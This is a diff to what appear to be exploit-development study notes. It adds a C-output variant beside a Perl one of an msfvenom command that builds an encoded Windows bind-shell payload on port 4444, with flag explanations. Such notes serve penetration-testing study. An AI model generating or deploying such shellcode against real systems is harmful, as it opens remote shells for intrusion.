@@ -80,7 +80,8 @@ Exploit and execute attacking command at a specific address
 * Can use Encoder: x86/alpha_upper to avoid invalid characters in shell code (bigger size payload, btw)
 
 Sample msfvenom
-* `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f perl EXITFUNC=seh LPORT=4444 `
+* In Perl: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f perl EXITFUNC=seh LPORT=4444 `
+* In C: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f c EXITFUNC=seh LPORT=4444 `
 * -p –payload name
 * -e –encode format
 * -b –bad characters to omit <======= (In this case “\x00” and “\x0a”)
